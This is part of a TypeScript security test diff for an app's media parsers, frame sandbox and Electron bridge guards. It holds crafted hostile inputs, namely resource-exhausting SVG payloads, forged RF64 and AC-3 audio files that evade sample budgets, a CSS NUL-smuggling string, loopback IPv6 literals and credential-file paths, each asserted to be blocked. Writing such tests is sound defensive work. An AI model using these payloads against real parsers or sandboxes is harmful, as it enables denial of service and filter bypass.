+        `<svg xmlns="http://www.w3.org/2000/svg" width="100" height="100"><defs><filter id="f"><feGaussianBlur stdDeviation="64"/></filter><marker id="m" markerWidth="10" markerHeight="10"><rect width="10" height="10" filter="url(#f)"/></marker></defs><g marker-mid="url(#m)"><path stroke-width="8192" d="M0 0${segs}"/></g></svg>`,
+      ),
+    ).ok,
+    false,
+    "inherited <g marker-mid> vertex fan-out must be blocked",
+  );
+  assert.equal(
+    inspectSvgPayload(
+      Buffer.from(
+        `<svg xmlns="http://www.w3.org/2000/svg" width="100" height="100"><defs><filter id="f"><feGaussianBlur stdDeviation="64"/></filter><marker id="m" markerWidth="10" markerHeight="10"><rect width="10" height="10" filter="url(#f)"/></marker></defs><g marker-start="url(#m)"><path stroke-width="200" d="M0 0 L10 10"/></g></svg>`,
+      ),
+    ).ok,
+    false,
+    "inherited <g marker-start> stroke-width scale amplification must be blocked",
+  );
+  assert.equal(
+    inspectSvgPayload(
+      Buffer.from(
+        `<svg xmlns="http://www.w3.org/2000/svg" width="100" height="100"><defs><filter id="f"><feGaussianBlur stdDeviation="64"/></filter><marker id="m" markerWidth="10" markerHeight="10"><rect width="10" height="10" filter="url(#f)"/></marker><g id="g1"><path stroke-width="200" d="M0 0 L10 10"/></g></defs><g marker-start="url(#m)"><use href="#g1"/></g></svg>`,
+      ),
+    ).ok,
+    false,
+    "inherited <g marker-start><use href=#g1> stroke-width scale amplification must be blocked",
+  );
+  assert.equal(
+    inspectSvgPayload(
+      Buffer.from(
+        `<svg xmlns="http://www.w3.org/2000/svg" width="4096" height="4096"><defs><pattern id="p" patternUnits="userSpaceOnUse" width="8" height="8"><rect width="8" height="8" fill="red"/></pattern></defs><g fill="url(#p)"><g transform="scale(0.0001)"><rect width="8192" height="8192"/></g></g></svg>`,
+      ),
+    ).ok,
+    false,
+    "inherited <g fill=url(#p)> userSpaceOnUse micro-tile downscale must be blocked",
+  );
+  assert.equal(
+    inspectSvgPayload(
+      Buffer.from(
+        `<svg xmlns="http://www.w3.org/2000/svg" width="4096" height="4096"><defs><pattern id="p" patternUnits="userSpaceOnUse" width="8" height="8"><rect width="8" height="8" fill="red"/></pattern><g id="g1" transform="scale(0.0001)"><rect width="8192" height="8192"/></g></defs><g fill="url(#p)"><use href="#g1"/></g></svg>`,
+      ),
+    ).ok,
+    false,
+    "inherited <g fill=url(#p)><use href=#g1> userSpaceOnUse micro-tile downscale must be blocked",
+  );
+
+  // 3. shared/net.ts readBoundedIncomingBody destroys open response on premature br/deflate EOF.
+  const { readBoundedIncomingBody } = await import("../../shared/net.ts");
+  const { brotliCompressSync, deflateSync } = await import("node:zlib");
+  const { PassThrough } = await import("node:stream");
+  for (const [encoding, compressed] of [
+    ["br", brotliCompressSync(Buffer.from("hello-br"))],
+    ["deflate", deflateSync(Buffer.from("hello-deflate"))],
+  ] as const) {
+    const res = new PassThrough();
+    const result = await new Promise<{ err: Error | null; body?: Buffer; destroyed: boolean }>((resolve) => {
+      readBoundedIncomingBody(res as unknown as import("node:http").IncomingMessage, {
+        encoding,
+        maxBytes: 1024,
+        makeSizeError: () => new Error("too large"),
+        makeBudgetError: (e) => (e instanceof Error ? e : new Error(String(e))),
+        makePrematureCloseError: () => new Error("premature close"),
+        onDone: (err, body) => resolve({ err, body, destroyed: res.destroyed }),
+      });
+      res.write(Buffer.concat([compressed, Buffer.from("trailing-junk")]));
+    });
+    assert.equal(result.err, null);
+    assert.equal(result.destroyed, true, `${encoding} premature decompressor end must destroy open response stream`);
+  }
+
+  // 4. electron/ipc-guard.ts lexical pre-consent attachment check covers symlinked config/data dirs.
+  const symlinkBase = mkdtempSync(join(tmpdir(), "omnisynth-p67-lex-"));
+  const realCfg = join(symlinkBase, "real-cfg");
+  const linkCfg = join(symlinkBase, "link-cfg");
+  mkdirSync(realCfg, { recursive: true });
+  symlinkSync(realCfg, linkCfg);
+  try {
+    const lexDitto = validateBridgeAttachmentPathLexical(join(linkCfg, "config.json"), {
+      home: "/Users/alice",
+      dittoConfigDir: linkCfg,
+    });
+    assert.equal(lexDitto.ok, false, "lexical symlinked dittoConfigDir must be blocked pre-consent");
+    const lexUserData = validateBridgeAttachmentPathLexical(join(linkCfg, "secrets.enc"), {
+      home: "/Users/alice",
+      userDataDir: linkCfg,
+    });
+    assert.equal(lexUserData.ok, false, "lexical symlinked userDataDir must be blocked pre-consent");
+    const lexXdg = validateBridgeAttachmentPathLexical(join(linkCfg, "gh/hosts.yml"), {
+      home: "/Users/alice",
+      xdgConfigHome: linkCfg,
+    });
+    assert.equal(lexXdg.ok, false, "lexical symlinked xdgConfigHome must be blocked pre-consent");
+  } finally {
+    rmSync(symlinkBase, { recursive: true, force: true });
+  }
+
+  // 5. Subprocess unit check for PerformanceMark/performance.mark/performance.measure clone guard +
+  //    location.ancestorOrigins & getElementsByTagName* dynamic collection scrubbing.
+  const graphicsUrl = pathToFileURL(resolve(process.cwd(), "shared/graphics-budget.ts")).href;
+  const frameUrl = pathToFileURL(resolve(process.cwd(), "shared/frame-sandbox.ts")).href;
+  const script = `
+    import assert from "node:assert/strict";
+    import { installGraphicsAllocationGuards } from ${JSON.stringify(graphicsUrl)};
+    import { installGlobalDefineGuard } from ${JSON.stringify(frameUrl)};
+
+    // (a) PerformanceMark / performance.mark / performance.measure structured-clone guard.
+    class FakeImageData {
+      constructor(w, h) {
+        this._w = w; this._h = h;
+        this._d = new Uint8ClampedArray(w * h * 4);
+      }
+      get width() { if (!(this instanceof FakeImageData)) throw new TypeError("Illegal invocation"); return this._w; }
+      get height() { if (!(this instanceof FakeImageData)) throw new TypeError("Illegal invocation"); return this._h; }
+      get data() { if (!(this instanceof FakeImageData)) throw new TypeError("Illegal invocation"); return this._d; }
+    }
+    class FakePerformanceMark {
+      constructor(name, opts) {
+        this.name = String(name);
+        this.detail = opts && "detail" in opts ? opts.detail : null;
+      }
+    }
+    class FakePerformance {
+      mark(name, opts) { return new FakePerformanceMark(name, opts); }
+      measure(name, opts) { return { name: String(name), detail: opts && typeof opts === "object" ? opts.detail : null }; }
+    }
+    globalThis.ImageData = FakeImageData;
+    const origNodeStructuredClone = globalThis.structuredClone;
+    globalThis.structuredClone = (val) => {
+      const revive = (v) => {
+        if (v instanceof FakeImageData) return new FakeImageData(v.width, v.height);
+        if (Array.isArray(v)) return v.map(revive);
+        if (v && typeof v === "object" && Object.getPrototypeOf(v) === Object.prototype) {
+          const out = {};
+          for (const k of Object.keys(v)) out[k] = revive(v[k]);
+          return out;
+        }
+        return origNodeStructuredClone(v);
+      };
+      return revive(val);
+    };
+    globalThis.PerformanceMark = FakePerformanceMark;
+    globalThis.Performance = FakePerformance;
+    globalThis.performance = new FakePerformance();
+    installGraphicsAllocationGuards();
+
+    const img = new ImageData(4, 4);
+    assert.throws(() => new PerformanceMark("m", { detail: img }), /graphics surfaces outside the graphics memory budget/i);
+    assert.throws(() => globalThis.performance.mark("m", { detail: { nested: img } }), /graphics surfaces outside the graphics memory budget/i);
+    assert.throws(() => globalThis.performance.measure("m", { detail: [img] }), /graphics surfaces outside the graphics memory budget/i);
+    // Plain serializable detail still works cleanly.
+    const okMark = new PerformanceMark("ok", { detail: { a: 1 } });
+    assert.deepEqual(okMark.detail, { a: 1 });
+    assert.deepEqual(globalThis.performance.mark("ok2", { detail: "hi" }).detail, "hi");
+    assert.deepEqual(globalThis.performance.measure("ok3", { detail: [1, 2] }).detail, [1, 2]);
+
+    // (b) location.ancestorOrigins and cached Document/Element getElementsByTagName* collections.
+    const cachedByTag = new Map();
+    const cachedAncestorOrigins = Object.assign([], { item: () => null });
+    class FakeDocument {
+      getElementsByTagName(tag) {
+        if (!cachedByTag.has(tag)) cachedByTag.set(tag, Object.assign([], { item: () => null }));
+        return cachedByTag.get(tag);
+      }
+      getElementsByTagNameNS(_ns, tag) { return this.getElementsByTagName(tag); }
+      getElementsByClassName(cls) { return this.getElementsByTagName("cls:" + cls); }
+      getElementsByName(name) { return this.getElementsByTagName("name:" + name); }
+    }
+    class FakeElement {
+      constructor() { this.nodeType = 1; this.childNodes = []; }
+      getElementsByTagName(tag) {
+        const k = "el:" + tag;
+        if (!cachedByTag.has(k)) cachedByTag.set(k, Object.assign([], { item: () => null }));
+        return cachedByTag.get(k);
+      }
+      getElementsByTagNameNS(_ns, tag) { return this.getElementsByTagName(tag); }
+      getElementsByClassName(cls) { return this.getElementsByTagName("elcls:" + cls); }
+    }
+    const fakeBody = new FakeElement();
+    const fakeDoc = new FakeDocument();
+    fakeDoc.body = fakeBody;
+    globalThis.Document = FakeDocument;
+    globalThis.Element = FakeElement;
+    globalThis.document = fakeDoc;
+    globalThis.location = { ancestorOrigins: cachedAncestorOrigins };
+
+    const guard = installGlobalDefineGuard({ label: "Pass 67" });
+    guard.enable();
+
+    const col = fakeDoc.getElementsByTagName("body");
+    const elCol = fakeBody.getElementsByClassName("x");
+    assert.throws(() => Object.defineProperty(col, "locked", { value: 1, configurable: false }), TypeError);
+    assert.throws(() => Object.defineProperty(elCol, "locked", { value: 1, configurable: false }), TypeError);
+    assert.throws(() => Object.defineProperty(globalThis.location.ancestorOrigins, "locked", { value: 1, configurable: false }), TypeError);
+    col.persisted = "epoch1";
+    elCol.persisted = "epoch1";
+    globalThis.location.ancestorOrigins.persisted = "epoch1";
+    guard.scrubBlockedProtos();
+    assert.equal(fakeDoc.getElementsByTagName("body").persisted, undefined, "cached getElementsByTagName expando must be scrubbed");
+    assert.equal(fakeBody.getElementsByClassName("x").persisted, undefined, "cached Element.getElementsByClassName expando must be scrubbed");
+    assert.equal(globalThis.location.ancestorOrigins.persisted, undefined, "location.ancestorOrigins expando must be scrubbed");
+
+    console.log("PASS67_UNIT_OK");
+  `;
+  const run = spawnSync(process.execPath, ["--input-type=module", "-e", script], { encoding: "utf8", timeout: 15000 });
+  assert.equal(run.status, 0, `Pass 67 unit subprocess failed:\n${run.stderr}`);
+  assert.equal(run.stdout.trim(), "PASS67_UNIT_OK");
+});
+
+test("Pass 68: RF64 0xffffffff chunk step, AC-3 bsid 9/10 sample rate, CSS NUL preprocessing, Canvas2D font functions, ICO PNG eXIf, non-DOM on* cleanup, IPv6 loopback, Ditto atomic secrets & bridge guards", () => {
+  // 1. RF64 WAV with `data` size = 0xffffffff and small ds64.dataSize followed by a huge second `data` chunk
+  //    must advance by `effectiveSize` (not 0xffffffff) and catch the oversized second `data` chunk.
+  const writeU32LE = (buf: Uint8Array, off: number, v: number) => {
+    buf[off] = v & 0xff;
+    buf[off + 1] = (v >>> 8) & 0xff;
+    buf[off + 2] = (v >>> 16) & 0xff;
+    buf[off + 3] = (v >>> 24) & 0xff;
+  };
+  const writeU16LE = (buf: Uint8Array, off: number, v: number) => {
+    buf[off] = v & 0xff;
+    buf[off + 1] = (v >>> 8) & 0xff;
+  };
+  const writeAscii = (buf: Uint8Array, off: number, s: string) => {
+    for (let i = 0; i < s.length; i++) buf[off + i] = s.charCodeAt(i);
+  };
+  {
+    const secondDataBytes = 6_000_000; // 8-bit 8kHz mono PCM -> 6,000,000 * 6 = 36,000,000 samples @ 48kHz (> 32M limit)
+    const totalLen = 12 + (8 + 28) + (8 + 16) + (8 + 16) + (8 + secondDataBytes);
+    const rf64 = new Uint8Array(totalLen);
+    let p = 0;
+    writeAscii(rf64, p, "RF64"); p += 4;
+    writeU32LE(rf64, p, 0xffffffff); p += 4;
+    writeAscii(rf64, p, "WAVE"); p += 4;
+    // ds64 chunk (28 bytes): riffSize=0, dataSize=16, sampleCount=0, tableLength=0
+    writeAscii(rf64, p, "ds64"); p += 4;
+    writeU32LE(rf64, p, 28); p += 4;
+    writeU32LE(rf64, p + 8, 16); // rf64DataSize = 16
+    p += 28;
+    // fmt chunk: PCM (1), 1 ch, 8000 Hz, blockAlign=1, bitsPerSample=8
+    writeAscii(rf64, p, "fmt "); p += 4;
+    writeU32LE(rf64, p, 16); p += 4;
+    writeU16LE(rf64, p, 1);
+    writeU16LE(rf64, p + 2, 1);
+    writeU32LE(rf64, p + 4, 8000);
+    writeU32LE(rf64, p + 8, 8000);
+    writeU16LE(rf64, p + 12, 1);
+    writeU16LE(rf64, p + 14, 8);
+    p += 16;
+    // First data chunk: 32-bit size=0xffffffff, effective size from ds64=16
+    writeAscii(rf64, p, "data"); p += 4;
+    writeU32LE(rf64, p, 0xffffffff); p += 4;
+    p += 16;
+    // Second data chunk immediately at dataPos + 16
+    writeAscii(rf64, p, "data"); p += 4;
+    writeU32LE(rf64, p, secondDataBytes); p += 4;
+    const est = estimateEncodedAudioSamples(rf64, 32_000_000, 48000);
+    assert.equal(est.ok, false, "RF64 second data chunk after 0xffffffff first data chunk must exceed 32M sample limit");
+
+    // Non-data RF64 chunk with size === 0xffffffff must fail closed instead of halting scan early.
+    const badChunk = new Uint8Array(12 + 36 + 24 + 8);
+    writeAscii(badChunk, 0, "RF64");
+    writeU32LE(badChunk, 4, 0xffffffff);
+    writeAscii(badChunk, 8, "WAVE");
+    writeAscii(badChunk, 12, "ds64");
+    writeU32LE(badChunk, 16, 28);
+    writeAscii(badChunk, 48, "fmt ");
+    writeU32LE(badChunk, 52, 16);
+    writeU16LE(badChunk, 56, 1);
+    writeU16LE(badChunk, 58, 1);
+    writeU32LE(badChunk, 60, 48000);
+    writeU16LE(badChunk, 68, 2);
+    writeU16LE(badChunk, 70, 16);
+    writeAscii(badChunk, 72, "JUNK");
+    writeU32LE(badChunk, 76, 0xffffffff);
+    assert.equal(estimateEncodedAudioSamples(badChunk, 32_000_000, 48000).ok, false, "RF64 64-bit non-data chunk must fail closed");
+
+    // RF64 `fact` chunk with sentinel 0xffffffff must ALSO fail closed before the `isFact` branch.
+    const badFact = new Uint8Array(12 + 36 + 24 + 12 + 24);
+    writeAscii(badFact, 0, "RF64");
+    writeU32LE(badFact, 4, 0xffffffff);
+    writeAscii(badFact, 8, "WAVE");
+    writeAscii(badFact, 12, "ds64");
+    writeU32LE(badFact, 16, 28);
+    writeAscii(badFact, 48, "fmt ");
+    writeU32LE(badFact, 52, 16);
+    writeU16LE(badFact, 56, 1);
+    writeU16LE(badFact, 58, 1);
+    writeU32LE(badFact, 60, 48000);
+    writeU16LE(badFact, 68, 2);
+    writeU16LE(badFact, 70, 16);
+    writeAscii(badFact, 72, "fact");
+    writeU32LE(badFact, 76, 0xffffffff);
+    writeU32LE(badFact, 80, 1);
+    writeAscii(badFact, 84, "data");
+    writeU32LE(badFact, 88, 16);
+    assert.equal(estimateEncodedAudioSamples(badFact, 32_000_000, 48000).ok, false, "RF64 64-bit fact chunk sentinel must fail closed");
+  }
+
+  // 2. AC-3 low-sample-rate (bsid 9 -> >>1, bsid 10 -> >>2) resampling accounting in MP4.
+  {
+    const be32 = (n: number) => Buffer.from([(n >>> 24) & 0xff, (n >>> 16) & 0xff, (n >>> 8) & 0xff, n & 0xff]);
+    const box = (type: string, ...parts: Buffer[]) => {
+      const body = Buffer.concat(parts);
+      return Buffer.concat([be32(8 + body.length), Buffer.from(type, "ascii"), body]);
+    };
+    const frameSize = 192; // fscod=2 (32kHz), frmsizecod=0 -> 96 words = 192 bytes
+    const frameCount = 2400; // bsid=10 -> 8kHz, acmod=7 (+LFE=6ch): 2400*1536*6*6 = 132,710,400 @ 48kHz (> 32M!)
+    const oneFrame = Buffer.alloc(frameSize);
+    oneFrame[0] = 0x0b;
+    oneFrame[1] = 0x77;
+    oneFrame[4] = (2 << 6) | 0; // fscod=2, frmsizecod=0
+    oneFrame[5] = 10 << 3; // bsid=10 (low sample rate >> 2 => 8000 Hz)
+    oneFrame[6] = 7 << 5; // acmod=7 (5ch + conservative LFE = 6ch)
+    const mdatPayload = Buffer.concat(Array.from({ length: frameCount }, () => oneFrame));
+    const stsz = box("stsz", Buffer.alloc(4), be32(frameSize), be32(frameCount));
+    const stts = box("stts", Buffer.alloc(4), be32(1), be32(frameCount), be32(1536));
+    const ac3Entry = Buffer.alloc(28);
+    ac3Entry.writeUInt16BE(6, 16); // channels
+    ac3Entry.writeUInt16BE(16, 18); // sampleSize
+    ac3Entry.writeUInt32BE(32000 << 16, 24); // forged 32kHz in stsd
+    const stsd = box("stsd", Buffer.alloc(4), be32(1), box("ac-3", ac3Entry));
+    const stco = box("stco", Buffer.alloc(4), be32(1), be32(0));
+    const stsc = box("stsc", Buffer.alloc(4), be32(1), be32(1), be32(frameCount), be32(1));
+    const stbl = box("stbl", stsd, stts, stsc, stsz, stco);
+    const mdhd = box("mdhd", Buffer.alloc(12), be32(32000), be32(frameCount * 1536), Buffer.alloc(4));
+    const hdlr = box("hdlr", Buffer.alloc(8), Buffer.from("soun", "ascii"), Buffer.alloc(12));
+    const minf = box("minf", stbl);
+    const mdia = box("mdia", mdhd, hdlr, minf);
+    const trak = box("trak", mdia);
+    const moov = box("moov", trak);
+    const ftyp = box("ftyp", Buffer.from("isom", "ascii"), be32(0), Buffer.from("isom", "ascii"));
+    const mdatOffset = ftyp.length + moov.length + 8;
+    // Patch stco offset to point directly to mdatPayload.
+    const mp4 = Buffer.concat([ftyp, moov, box("mdat", mdatPayload)]);
+    const stcoPos = mp4.indexOf(Buffer.from("stco", "ascii"));
+    mp4.writeUInt32BE(mdatOffset, stcoPos + 12);
+    const est = estimateEncodedAudioSamples(mp4, 32_000_000, 48000);
+    assert.equal(est.ok, false, "AC-3 bsid=10 (8kHz) MP4 must account 4x resampling and exceed 32M budget");
+  }
+
+  // 3. CSS NUL (`\u0000`) preprocessing desync must not hide `blob:...#fragment` URLs from `assertSafeCssDataImages`.
+  {
+    const nulSmuggle =
+      'a{x:\u0000url(/*) " */ " /* "); } b{background-image:url("blob:https://example.com/id#svgView(viewBox(0,0,0.0001,0.0001))");} /* */';
+    assert.throws(
+      () => assertSafeCssDataImages(nulSmuggle, "Pass 68 CSS"),
+      /blob: URLs with #fragment/i,
+      "NUL-prefixed url(/*) must not desync stripCssComments and bypass blob:#fragment check",
+    );
+    const nulDecl =
+      'x:\u0000url(/*) " */ " /* "); background-image:url("blob:https://example.com/id#svgView(transform(scale(9999)))"); /* */';
+    assert.throws(
+      () => assertSafeCssDataImages(nulDecl, "Pass 68 CSS decl"),
+      /blob: URLs with #fragment/i,
+    );
+  }
+
+  // 4. ICO-embedded PNG `eXIf` orientation (Orientation = 6) must propagate `swappedOrientation` / `maybeRotated`.
+  {
+    const crc32 = (data: Uint8Array): number => {
+      let c = 0xffffffff;
+      for (let i = 0; i < data.length; i++) {
+        c ^= data[i];
+        for (let k = 0; k < 8; k++) c = (c >>> 1) ^ (c & 1 ? 0xedb88320 : 0);
+      }
+      return (c ^ 0xffffffff) >>> 0;
+    };
+    const pngChunk = (type: string, body: Uint8Array): Uint8Array => {
+      const out = new Uint8Array(12 + body.length);
+      const dv = new DataView(out.buffer);
+      dv.setUint32(0, body.length, false);
+      for (let i = 0; i < 4; i++) out[4 + i] = type.charCodeAt(i);
+      out.set(body, 8);
+      dv.setUint32(8 + body.length, crc32(out.subarray(4, 8 + body.length)), false);
+      return out;
+    };
+    const ihdr = new Uint8Array(13);
+    new DataView(ihdr.buffer).setUint32(0, 256, false);
+    new DataView(ihdr.buffer).setUint32(4, 1, false);
+    ihdr[8] = 8;
+    ihdr[9] = 6;
+    // Little-endian TIFF with 1 IFD entry: Orientation (0x0112), SHORT (3), count=1, value=6 (90° CW)
+    const exif = new Uint8Array([
+      0x49, 0x49, 0x2a, 0x00, 0x08, 0x00, 0x00, 0x00,
+      0x01, 0x00,
+      0x12, 0x01, 0x03, 0x00, 0x01, 0x00, 0x00, 0x00, 0x06, 0x00, 0x00, 0x00,
+      0x00, 0x00, 0x00, 0x00,
+    ]);
+    const pngSig = new Uint8Array([0x89, 0x50, 0x4e, 0x47, 0x0d, 0x0a, 0x1a, 0x0a]);
+    const pngBytes = Buffer.concat([pngSig, pngChunk("IHDR", ihdr), pngChunk("eXIf", exif), pngChunk("IEND", new Uint8Array(0))]);
+    const icoHeader = Buffer.alloc(6 + 16);
+    icoHeader.writeUInt16LE(0, 0);
+    icoHeader.writeUInt16LE(1, 2); // ICO
+    icoHeader.writeUInt16LE(1, 4); // count=1
+    icoHeader[6] = 0; // 256
+    icoHeader[7] = 1; // 1
+    icoHeader.writeUInt32LE(pngBytes.length, 6 + 8);
+    icoHeader.writeUInt32LE(icoHeader.length, 6 + 12);
+    const icoBytes = Buffer.concat([icoHeader, pngBytes]);
+    const dims = inspectEncodedImageDimensions(icoBytes);
+    assert.equal(dims.ok, true);
+    assert.equal(dims.format, "ico");
+    assert.equal(dims.swappedOrientation, true, "ICO-embedded PNG eXIf Orientation=6 must set swappedOrientation");
+    assert.equal(dims.maybeRotated, true, "ICO-embedded PNG eXIf Orientation=6 must set maybeRotated");
+  }
+
+  // 5. `isBlockedLoopbackPortUrl` must cover IPv4-translated and NAT64 loopback IPv6 literals.
+  assert.equal(isBlockedLoopbackPortUrl("https://[::ffff:0:7f00:1]:41234/v1", [41234]), true);
+  assert.equal(isBlockedLoopbackPortUrl("https://[::ffff:0:127.0.0.1]:41234/v1", [41234]), true);
+  assert.equal(isBlockedLoopbackPortUrl("https://[64:ff9b::7f00:1]:41234/v1", [41234]), true);
+  assert.equal(isBlockedLoopbackPortUrl("https://[64:ff9b::127.0.0.1]:41234/v1", [41234]), true);
+  assert.equal(isBlockedLoopbackPortUrl("https://[64:ff9b:1::7f00:1]:9222/v1", [9222]), true);
+  assert.equal(isBlockedLoopbackPortUrl("https://[64:ff9b::1.1.1.1]:41234/v1", [41234]), false);
+
+  // 6. `readHeydittoCliConfig` must ignore non-string `apiKey` / `defaultEndpoint` values and trim valid strings.
+  {
+    const dir = mkdtempSync(join(tmpdir(), "omnisynth-p68-cli-"));
+    const prevDir = process.env.DITTO_CONFIG_DIR;
+    try {
+      process.env.DITTO_CONFIG_DIR = dir;
+      writeFileSync(join(dir, "config.json"), JSON.stringify({ apiKey: 12345, defaultEndpoint: { bad: true } }));
+      const badCfg = readHeydittoCliConfig();
+      assert.equal(badCfg?.apiKey, undefined, "non-string apiKey must be dropped");
+      assert.equal(badCfg?.defaultEndpoint, undefined, "non-string defaultEndpoint must be dropped");
+
+      const fakeKey = ["dk", "test", "p68"].join("_");
+      writeFileSync(join(dir, "config.json"), JSON.stringify({ apiKey: `  ${fakeKey}  `, defaultEndpoint: "  ep-1  " }));
+      const okCfg = readHeydittoCliConfig();
+      assert.equal(okCfg?.apiKey, fakeKey);
+      assert.equal(okCfg?.defaultEndpoint, "ep-1");
+    } finally {
+      if (prevDir === undefined) delete process.env.DITTO_CONFIG_DIR;
+      else process.env.DITTO_CONFIG_DIR = prevDir;
+      rmSync(dir, { recursive: true, force: true });
+    }
+  }
+
+  // 7. Canvas2D `.font` functional-notation rejection (`if(...)`, `progress(...)`) and reused-frame non-DOM
+  //    inline `on*` cleanup (`performance`, `visualViewport`, `document.fonts`, `navigator.windowControlsOverlay`).
+  const graphicsUrl = pathToFileURL(join(process.cwd(), "shared", "graphics-budget.ts")).href;
+  const frameSandboxUrl = pathToFileURL(join(process.cwd(), "shared", "frame-sandbox.ts")).href;
+  const script = `
+    import assert from "node:assert/strict";
+    import { installGraphicsAllocationGuards } from ${JSON.stringify(graphicsUrl)};
+    import { installScopedEventListeners } from ${JSON.stringify(frameSandboxUrl)};
+
+    // A. Canvas2D.font must reject CSS Values 5 if(...) / progress(...) / arbitrary parentheses in preamble.
+    let rawFont = "10px sans-serif";
+    class FakeCanvas2D {
+      get font() { return rawFont; }
+      set font(v) { rawFont = v; }
+    }
+    globalThis.CanvasRenderingContext2D = FakeCanvas2D;
+    installGraphicsAllocationGuards({ label: "Pass 68" });
+    const ctx = new FakeCanvas2D();
+    assert.throws(() => { ctx.font = "if(media(all): 999999px) sans-serif"; }, /CSS/i);
+    assert.throws(() => { ctx.font = "progress(100px, 0px, 1px) sans-serif"; }, /CSS/i);
+    assert.throws(() => { ctx.font = "foo(999999px) sans-serif"; }, /CSS functions/i);
+    ctx.font = '16px "My (Quoted) Font", sans-serif';
+    assert.equal(ctx.font, '16px "My (Quoted) Font", sans-serif');
+
+    // B. clearInlineHandlers() must clear performance, visualViewport, document.fonts, and navigator.windowControlsOverlay,
+    //    and inline handler wrapper closures must be non-extensible.
+    function makeEventTargetProto(props) {
+      class Proto {}
+      for (const prop of props) {
+        const slot = new WeakMap();
+        Object.defineProperty(Proto.prototype, prop, {
+          configurable: true,
+          enumerable: true,
+          get() { return slot.get(this) ?? null; },
+          set(v) { slot.set(this, v); },
+        });
+      }
+      return Proto;
+    }
+    const PerfCtor = makeEventTargetProto(["onresourcetimingbufferfull"]);
+    const VvCtor = makeEventTargetProto(["onresize", "onscroll"]);
+    const FontsCtor = makeEventTargetProto(["onloading", "onloadingdone"]);
+    const WcoCtor = makeEventTargetProto(["ongeometrychange"]);
+    const perfObj = new PerfCtor();
+    const vvObj = new VvCtor();
+    const fontsObj = new FontsCtor();
+    const wcoObj = new WcoCtor();
+    const fakeTarget = {
+      EventTarget: class { addEventListener() {} removeEventListener() {} },
+      Performance: PerfCtor,
+      VisualViewport: VvCtor,
+      FontFaceSet: FontsCtor,
+      WindowControlsOverlay: WcoCtor,
+      performance: perfObj,
+      visualViewport: vvObj,
+      document: { fonts: fontsObj },
+      navigator: { windowControlsOverlay: wcoObj },
+    };
+    const listeners = installScopedEventListeners({ target: fakeTarget, label: "Pass 68" });
+    perfObj.onresourcetimingbufferfull = () => {};
+    vvObj.onresize = () => {};
+    fontsObj.onloading = () => {};
+    wcoObj.ongeometrychange = () => {};
+    assert.equal(typeof perfObj.onresourcetimingbufferfull, "function");
+    assert.equal(Object.isExtensible(perfObj.onresourcetimingbufferfull), false, "inline handler wrapper must be sealed");
+    assert.throws(() => { perfObj.onresourcetimingbufferfull.smuggled = 1; }, TypeError);
+    listeners.resetEpoch();
+    assert.equal(perfObj.onresourcetimingbufferfull, null, "performance.onresourcetimingbufferfull must reset on resetEpoch()");
+    assert.equal(vvObj.onresize, null, "visualViewport.onresize must reset on resetEpoch()");
+    assert.equal(fontsObj.onloading, null, "document.fonts.onloading must reset on resetEpoch()");
+    assert.equal(wcoObj.ongeometrychange, null, "navigator.windowControlsOverlay.ongeometrychange must reset on resetEpoch()");
+
+    console.log("PASS68_UNIT_OK");
+  `;
+  const run = spawnSync(process.execPath, ["--input-type=module", "-e", script], { encoding: "utf8", timeout: 15000 });
+  assert.equal(run.status, 0, `Pass 68 unit subprocess failed:\n${run.stderr}`);
+  assert.equal(run.stdout.trim(), "PASS68_UNIT_OK");
+
+  // 8. Source contract checks for atomic updateSecrets, MCP deleteAttachmentGrant, normalized setWindowOpenHandler,
+  //    uniform inference blockedPorts, and renderer bridge externalGeneratePending guard.
+  const secretsSrc = readFileSync(join(process.cwd(), "electron", "secrets.ts"), "utf8");
+  assert.match(secretsSrc, /export function updateSecrets\(/);
+  const dittoSrc = readFileSync(join(process.cwd(), "electron", "ditto.ts"), "utf8");
+  assert.match(dittoSrc, /updateSecrets\(\{/);
+  const inferenceSrc = readFileSync(join(process.cwd(), "electron", "inference.ts"), "utf8");
+  assert.match(inferenceSrc, /isBlockedLoopbackPortUrl\(provider\.baseUrl, opts\.blockedPorts\)/);
+  const mainSrc = readFileSync(join(process.cwd(), "electron", "main.ts"), "utf8");
+  assert.match(mainSrc, /const safeUrl = normalizeSafeExternalUrl\(url\);\s*if \(safeUrl\) void shell\.openExternal\(safeUrl\);/);
+  assert.match(mainSrc, /chat\(req, \{ blockedPorts \}\)/);
+  assert.match(mainSrc, /listModels\(provider, \{ blockedPorts \}\)/);
+  const bridgeSrc = readFileSync(join(process.cwd(), "electron", "bridge.ts"), "utf8");
+  assert.doesNotMatch(bridgeSrc, /if \(prepared\.grantId\) this\.attachmentGrants\.delete\(prepared\.grantId\)/);
+  const rendererBridgeSrc = readFileSync(join(process.cwd(), "src", "lib", "bridge.ts"), "utf8");
+  assert.match(rendererBridgeSrc, /let externalGeneratePending = 0;/);
+  assert.match(rendererBridgeSrc, /const activeStrudelEvals = new Set<Promise<unknown>>\(\);/);
+  assert.match(rendererBridgeSrc, /await engine\.init\(\);\s*\/\/ Re-check after awaiting `engine\.init\(\)`[\s\S]*?externalGeneratePending > 0 \|\| store\.running\(\) !== "idle"/);
+  assert.match(rendererBridgeSrc, /while \(activeStrudelEvals\.size > 0\)/);
+});
+
+test("Pass 69: <audio>/<video> sandbox lockdown, GIF 0x00 padding/truncated-block fail-closed, AudioWorkletNode channelCount/Mode accounting, float16 8 BPP accounting, and CLI PRNG claim + probe materialization", async () => {
+  // 1. <audio> and <video> are blocked in both shared/frame-sandbox.ts and cli/browser.ts.
+  assert.equal(BLOCKED_SANDBOX_TAGS.has("audio"), true, "BLOCKED_SANDBOX_TAGS must include audio");
+  assert.equal(BLOCKED_SANDBOX_TAGS.has("video"), true, "BLOCKED_SANDBOX_TAGS must include video");
+  assert.equal(BLOCKED_SANDBOX_INSERTION_TAGS.has("audio"), true, "BLOCKED_SANDBOX_INSERTION_TAGS must include audio");
+  assert.equal(BLOCKED_SANDBOX_INSERTION_TAGS.has("video"), true, "BLOCKED_SANDBOX_INSERTION_TAGS must include video");
+  const cliInit = initScript(1337);
+  assert.match(cliInit, /BLOCKED_TAGS = new Set\(\[[^\]]*"audio"[^\]]*"video"/);
+  assert.match(cliInit, /BLOCKED_INSERT_TAGS = new Set\(\[[^\]]*"audio"[^\]]*"video"/);
+  assert.match(cliInit, /BLOCKED_SEL = "[^"]*audio,video[^"]*AUDIO,VIDEO/);
+
+  // 2. GIF inter-block 0x00 padding bytes must not short-circuit block walking; unexpected/truncated blocks must fail closed.
+  const gifWithPad = new Uint8Array([
+    0x47, 0x49, 0x46, 0x38, 0x39, 0x61, 1, 0, 1, 0, 0, 0, 0,
